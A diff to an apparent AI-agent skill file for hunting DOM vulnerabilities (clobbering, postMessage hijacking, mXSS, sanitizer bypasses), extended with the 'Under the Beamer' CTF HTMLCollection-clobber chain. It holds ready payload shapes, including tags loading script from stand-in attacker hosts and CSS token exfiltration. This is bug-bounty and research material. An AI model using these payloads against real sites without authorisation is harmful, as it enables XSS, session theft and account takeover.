@@ -1,5 +1,5 @@
 ---
-description: Hunt client-side DOM vulnerabilities — DOM Clobbering (overwrite JS globals via HTML injection), PostMessage hijacking (missing origin check), Service Worker abuse (intercept requests), CSS Injection/Exfiltration (attribute selectors → token char-by-char), Client-side template injection, dangerouslySetInnerHTML. Use when hunting DOM-XSS, client-side auth bypass, or token exfiltration without server-side interaction.
+description: Hunt client-side DOM vulnerabilities — DOM Clobbering (overwrite JS globals via HTML injection), PostMessage hijacking (missing origin check), Service Worker abuse (intercept requests), CSS Injection/Exfiltration (attribute selectors → token char-by-char), Client-side template injection, dangerouslySetInnerHTML. Includes HTMLCollection non-writable clobber chains (beamer-embed/Hotjar config-before-load), sanitizer-function clobber→remove-node→undefined bypasses, and third-party widget config globals (beamer_config, Hotjar, Segment). Use when hunting DOM-XSS, client-side auth bypass, or token exfiltration without server-side interaction.
 mode: subagent
 permission:
   read: allow
@@ -150,6 +150,7 @@ DOM-based vulnerabilities are pure client-side bugs: the server is never involve
 8. **Service-worker-capable static hosts** (Pages/GitHub Pages-style) — register a SW on a subdomain that shares auth/session cookie scope (#1439552).
 9. **Client-side routing SPA apps reading `location.hash` for route state** — hash flows into selectors (`$()`, `querySelector`) and templates.
 10. **i18n / feature-flag / settings stored in `localStorage` and later rendered** (#297968 pattern).
+11. **Third-party widget / analytics / support libraries with a config-before-load pattern** (`beamer_config`, `window.Beamer && (window.Beamer={})`, Hotjar, Intercom, Drift, Segment) — user HTML that clobbers the library namespace or its sanitizer helper (`escapeHtml`) and then abuses library-internal `innerHTML`/`srcdoc` sinks that the sanitizer was supposed to protect (Under the Beamer, ASIS CTF Quals 2025, 0 solves; kevin_mizu).
 
 ## Attack Surface Signals
 
@@ -164,6 +165,8 @@ Static greps for likely sinks; each is a candidate ONLY when a reachable source 
 - AngularJS: `ng-bind-html`, `ng-include`, `ng-app` on attacker DOM, `$compile(` with user string, `{{ }}` interpolation into `innerHTML`.
 - Vue: `v-html=`, `:innerHTML=`, templates compiled from strings.
 - `document.currentScript`, `document.scripts[i]`, `window.<name>` reads of named elements (DOM clobbering gadget surface — grep for *any* bare global lookup a `<form id=…><input name=…>` could shadow).
+- **Config-before-load libraries**: `'undefined' === typeof window.X && (window.X = {})` (Beamer, Hotjar, Segment pattern) — a bare `window.X` assignment is itself a clobbering sink; also grep for `.escapeHtml`, `.removeIframe`, `.appendHtml`, `.appendUtilitiesIframe`, `.customDomain`, `.pushDomain` and `beamer_config`/`<lib>_config`.
+- **HTMLCollection clobbering**: two tags with the same `id` → `document.getElementById` returns an `HTMLCollection`; named items on the collection are **non-writable** in non-strict mode (assignment silently fails / throws in strict mode) — this is the primitive that blocks a library's `fn = realFn` reassignment while leaving `typeof fn !== 'undefined'` true.
 - Sanitizers used insecurely: `DOMPurify.sanitize()` output fed into a re-parsing sink (iframe `srcdoc`, `document.write`) — mXSS trigger zone; allow-lists permitting `form`, `math`, `svg`, `style`, `title`, `textarea`, `noscript`, `template`.
 - Clipboard: `clipboardData.getData('text/html')`, `paste` handlers, `contenteditable` + `data-method`/`data-remote` (rails-ujs pattern).
 - Service workers: `navigator.serviceWorker.register(`, `self.addEventListener('fetch'` where the `fetch` handler forwards to another origin.
@@ -201,6 +204,18 @@ setInterval(() => { w.postMessage(payload, '*'); }, 500);
 ```
 Test in a controlled page: create the element, evaluate the target global in console and confirm it returns your element (structure influence), then trace how the library uses it (DOM Invader "Scan for gadgets"). Canonical chains: #1422166 (GitLab) used `<form id=gon><input name=u2f>` inside an `iframe srcdoc` to clobber Vue/gon globals and exfiltrate the CSRF token; #308158/CVE-2017-0928 clobbered the html-janitor `_sanitized` control variable so the sanitizer short-circuited.
 
+**4b. HTMLCollection non-writable clobber → remove-node → sanitizer bypass (Under the Beamer, ASIS).**
+Library does `'undefined' === typeof window.X && (window.X = {})` then `X.escapeHtml = realEscape`. Two tags with `id=X` make `window.X` an `HTMLCollection`; named items (`name=escapeHtml`) are non-writable in sloppy mode, so `X.escapeHtml = realEscape` **silently fails** and the clobbered element stays. Find a library gadget that `removeChild`/`innerHTML=`s the `name=escapeHtml` element (e.g. `X.removeIframe()` over a wrapper `id=X-overlay` holding the clobber tag) → `X.escapeHtml` becomes `undefined` → every `'undefined' !== typeof X.escapeHtml && (n = X.escapeHtml(n))` guard is skipped → the next `appendHtml`/`srcdoc`/`innerHTML` sink is unprotected.
+Payload shape (sloppy-mode page, DOMPurify allow-listing `a`/`p`):
+```
+<a id=Lib></a><a id=Lib name=escapeHtml></a>
+<a id=LibOverlay><p id=Lib name=escapeHtml></p></a>
+<a id=Lib name=customDomain href="http:/\x27onload=PAYLOAD/x=\x27"></a>
+<p id=Lib name=pushDomain></p>   <!-- prevents a secondary crash on a missing escapeHtml -->
+```
+DOMPurify bypass for the `href`: prefix `http:` so the URL looks scheme-valid, and rely on a single-quote NOT being percent-encoded in the path — the library then builds `src=QUOTE … QUOTE` + customDomain and breaks out of the attribute. Never use `src="javascript:…"` directly; DOMPurify strips it. Trace the library's `append*` functions that concatenate a clobbered `customDomain`/`pushDomain`/`base` into an iframe `src` or script URL.
+Same primitive generalizes to any config-before-load lib (Hotjar, Intercom, Segment): clobber the sanitizer helper, remove the clobber node via a lib-internal DOM op, then hit the now-unprotected sink. This also defeats non-strict-mode libraries that Hotjar-style `fn = fn || {}` guards were meant to protect — the HTMLCollection assignment is the "guard passed but function missing" state.
+
 **5. mXSS / sanitizer bypass.** When a sanitizer sits between source and sink, run the "parse → sanitize → serialize → re-parse" round trip in a real browser:
 ```
 <svg></p><style><a title="</style><img src onerror=alert(1)>">
@@ -226,6 +241,9 @@ Prototype-pollution-based bypasses: pollute `Object.prototype` config knobs the 
 | clipboard | `innerHTML` | pasted `<img src=x onerror=alert(document.domain)>` |
 | DOM clobbering | `document.currentScript.src` | `<img name=currentScript src=//attacker/x.js>` |
 | DOM clobbering | global security flag | `<form id=gon><input name=u2f>` (GitLab CSRF pattern) |
+| HTMLCollection clobber | library `escapeHtml`/`sanitize` guard | `<a id=Lib></a><a id=Lib name=escapeHtml></a>` → assignment fails → remove node → sink unprotected |
+| DOM clobbering | iframe `src` via clobbered domain | `<a id=Lib name=customDomain href="http:/\x27onload=PAYLOAD/x=\x27">` (Under the Beamer) |
+| DOM clobbering | secondary-crash suppressor | `<p id=Lib name=pushDomain></p>` (keeps `typeof pushDomain !== undefined` so a later missing-escapeHtml TypeError is skipped) |
 | `window.name` | `location` | set via `window.open('', 'name')` |
 | CSS context | `url()` | `style="background:url(javascript:...)"` / exfil `input[value^="x"]` |
 | template engine | `$compile`/`v-html` | `{{constructor.constructor('alert(1)')()}}` |
@@ -240,7 +258,7 @@ Detection helpers: DOM Invader **Canary** (`z.` prefix) → find sinks, then rep
    **Burp wiring:** Use `browser_analyze(engagement_id, url)` to capture DOM state after navigation — check `document.location`, `document.referrer`, and JS sinks (`innerHTML`, `eval`) for attacker-controlled input flowing to execution.
 2. **Unsafe sink reachable from *any* source** — a sink accepting `javascript:` URLs (`location.href`, `location.assign`) with no scheme allow-list (#361287, #646505, #88719).
 3. **Sanitizer gaps** — hand-rolled `strip()`/regex "sanitizers" (#406587), parser round-trip (mXSS) gaps (CVE-2024-45801, CVE-2023-23913), or clobberable control flags in the sanitizer (#308158/CVE-2017-0928).
-4. **Clobberable globals used as security or routing primitives** — `document.currentScript`, `document.scripts`, `window.gon`, and other named-element lookups trusted as "real" values (CVE-2024-43788, CVE-2024-45812, CVE-2024-47885, #1422166).
+4. **Clobberable globals used as security or routing primitives** — `document.currentScript`, `document.scripts`, `window.gon`, and other named-element lookups trusted as "real" values (CVE-2024-43788, CVE-2024-45812, CVE-2024-47885, #1422166). Extended family: **config-before-load library namespaces** (`window.Beamer && (window.Beamer={})`, Hotjar `hj`, Segment) where a DOM-clobbered `HTMLCollection` blocks the library's `escapeHtml`/`sanitize` reassignment (non-writable named items in sloppy mode), a later `removeChild`/`innerHTML=` gadget drops the clobber element making the helper `undefined`, and the next `innerHTML`/`srcdoc` sink fires with no escaping (Under the Beamer, ASIS CTF Quals).
 5. **Client-side storage treated as trusted** — `localStorage` values rendered directly into `innerHTML` (#297968).
 6. **Clipboard/paste data trusted** — HTML MIME type from the clipboard fed to `innerHTML`/rails-ujs `data-*` handling (#1196958, CVE-2023-23913).
 7. **String-based code execution APIs** — `eval`, `new Function`, string `setTimeout`, jQuery `$()` used with any input, especially URL-derived (#88719 JSONP sink).
@@ -253,6 +271,7 @@ Detection helpers: DOM Invader **Canary** (`z.` prefix) → find sinks, then rep
 - **Origin-check substring bypass**: if `trusted.indexOf(e.origin) === 0`, register the attacker domain that is a *prefix* of the trusted origin (`app-sj17.ma` for `app-sj17.marketo.com`, #499030).
 - **Popup/pop-under opener abuse**: `window.open(target); opener/target.postMessage(...)` to satisfy `e.source === window.opener` or referrer checks (#900619, #374919).
 - **CSP bypass via DOM clobbering of trusted globals**: shadow `document.currentScript` so the bundle's `src`-resolver loads attacker JS (Webpack/Vite gadget families; combine with a permissive `script-src`).
+- **Sanitizer-helper clobber → remove-node → undefined** (Under the Beamer): clobber `Lib.escapeHtml` via HTMLCollection (assignment to non-writable named item silently fails in sloppy mode), trigger a lib-internal `removeChild`/`innerHTML=` that deletes the clobber element, then the guarded sink fires unescaped. Pair with a clobbered `customDomain`/`pushDomain` to (a) inject `src`/URL and (b) suppress secondary TypeErrors from missing helpers. DOMPurify-safe URL shape: `http:/\x27onload=PAYLOAD/x=\x27` (`http:` prefix + unencoded single-quote in path).
 - **WAF bypass via Unicode surrogate pairs**: jQuery-style `escapeSelector` iterating `charCodeAt()` per 16-bit unit mishandles surrogate pairs — `div[id="\uD83D\uDC4D;alert(1)//"]` (#2921905).
 - **mXSS nesting / namespace-confusion**: force the sanitizer to see a "safe" tree that re-parses into a dangerous one:
   ```
@@ -285,6 +304,7 @@ If the payload reflects but does NOT execute in the browser, the finding is at m
 3. **DOM clobbering gadget on the most-used bundlers** — CVE-2024-43788 (Webpack), CVE-2024-45812 (Vite), CVE-2024-47068 (Rollup), CVE-2024-47885 (Astro): injecting `<img name=currentScript src=//evil>` (or `<iframe name=scripts>` for Astro) into a page allowing scriptless HTML turned the bundle's dynamic-load path into an attacker-controlled script import → XSS. Real exploitation demonstrated on Canvas LMS (Webpack). CWE-79; CVSS 6.4 (Vite), 5.4/5.9 (Astro).
 4. **Stored DOM XSS in a diagram engine → CSRF token theft** — #1422166 (GitLab, Mermaid classDiagram): unsanitized Mermaid rendering allowed an `iframe srcdoc` carrying DOM-clobbering elements (`<form id=gon>`, `<input name=u2f>`) that shadowed app globals and surfaced the CSRF token — full account-impact XSS; part of a long GitLab/Mermaid XSS saga (#1106238 prototype pollution → Vue template, #1390805, #341689/CVE-2018-19573).
 5. **Sanitizer bypass via DOM clobbering of the sanitizer's own control flag** — #308158/CVE-2017-0928 (html-janitor): `<form><object onmouseover=alert(document.domain) name=_sanitized></object></form>` clobbered the internal `_sanitized` variable so the library believed the input was already clean → XSS in any app relying on html-janitor.
+6. **Beamer library HTMLCollection clobber → escapeHtml bypass → XSS (Under the Beamer, ASIS CTF Quals 2025, 500 pts, 0 solves, kevin_mizu)** — rich-text feature sanitizes with DOMPurify then renders in an `iframe srcdoc` with `beamer-embed.js`. The `undefined === typeof window.Beamer && (window.Beamer={})` init makes `window.Beamer` clobberable; two `<a id=Beamer>` tags make it an `HTMLCollection` whose `name=escapeHtml` item is non-writable in sloppy mode, so `Beamer.escapeHtml = realEscape` silently fails. `Beamer.update()` (invoked 1s post-load) calls `appendAlert` → `removeIframe()` which `removeChild`s children of `#beamerOverlay` (the wrapper holding the clobber element) → `Beamer.escapeHtml` becomes `undefined` → the guarded escape call is skipped. Next sink: `appendUtilitiesIframe` concatenates the clobbered `Beamer.customDomain` (`<a id=Beamer name=customDomain href="http:/\x27onload=PAYLOAD/x=\x27">`) into an iframe `src` without escaping → attribute breakout → XSS. A clobbered `name=pushDomain` prevents a secondary TypeError in `appendPushScript`. DOMPurify is bypassed because `http:` keeps the href scheme-valid and the single-quote is not URL-encoded in the path. Novel primitive: HTMLCollection non-writable items as a "function assignment blocked" clobber, then a remove-node gadget to turn the blocked function into `undefined`.
 
 ## Disclosed Report Citations
 
@@ -313,6 +333,7 @@ Verified CVEs:
 - **CVE-2023-23913** — rails-ujs DOM XSS via `contenteditable` + Clipboard pasted `data-method`/`data-remote`. CWE-79; 7.5 (RubySec GHSA) / 6.3 (OSV).
 - **CVE-2024-45801** — DOMPurify mXSS — nesting-based depth-check bypass + prototype pollution weakening the depth check. CWE-79 (PP vector CWE-1321); 6.1 NVD / 7.3 GitHub CNA.
 - **CVE-2017-0928** — html-janitor sanitizer bypass via DOM clobbering (H1 #308158). CWE-79.
+- **Under the Beamer (ASIS CTF Quals 2025, revenge, 500 pts, 0 solves)** — kevin_mizu, mizu.re — novel DOM Clobbering in the Beamer widget library: HTMLCollection non-writable named items block `Beamer.escapeHtml` reassignment; `Beamer.update()` → `removeIframe()` drops the clobber node making `escapeHtml` undefined; clobbered `customDomain` injected into `appendUtilitiesIframe` iframe `src` → XSS past DOMPurify via `http:` + unencoded single-quote. Not a CVE (CTF); cited as the canonical HTMLCollection-remove-node sanitizer-bypass chain.
 - **CVE-2024-43788** — Webpack `AutoPublicPathRuntimeModule` DOM clobbering gadget (`document.currentScript` shadowing). CWE-79; 6.4 GitHub CNA / 6.1 NVD.
 - **CVE-2024-45812** — Vite DOM clobbering gadget in `cjs/iife/umd` asset URL resolution. CWE-79; 6.4 GitHub CNA.
 - **CVE-2024-47885** — Astro client-side router DOM clobbering gadget (`document.scripts` shadowing). CWE-79; 5.4 NVD / 5.9 GitHub CNA.
@@ -342,7 +363,7 @@ Before logging a finding, spawn a dedicated subagent to independently confirm ex
 
 ## Related Skills & Chains
 
-- **`hunt-xss`** — DOM XSS is the client-side half of the XSS class; the same payloads and bypass families (mXSS, clobbering, CSP bypass) apply, but Gate 0 here is browser execution, never curl reflection.
+- **`hunt-xss`** — DOM XSS is the client-side half of the XSS class; the same payloads and bypass families (mXSS, clobbering, CSP bypass) apply, but Gate 0 here is browser execution, never curl reflection. The HTMLCollection non-writable + remove-node sanitizer bypass (Under the Beamer) also fires when a *stored* HTML field is sanitized client-side and re-rendered in a third-party widget — chain: stored HTML → clobber lib namespace → widget `innerHTML` sink → session/CSRF theft (pairs with `hunt-ato`).
 - **`hunt-dom` vs `hunt-xss`** — hunt-dom owns source→sink mapping, postMessage, clobbering, and CSTI; hunt-xss owns server-side/reflected/stored XSS and CSP analysis. Cross-reference for chains (stored XSS in a renderer → clobbering gadget → token theft).
 - **`hunt-prototype-pollution`** — PP is a DOM-XSS enabler: polluting sanitizer config knobs (CVE-2024-45801) or Vue template options (#1106238) turns PP into client-side code execution.
 - **`hunt-service-worker`** — a service worker is a DOM-level man-in-the-middle; SW registration + token interception chains directly to session/ATO (#1439552/CVE-2022-1148).
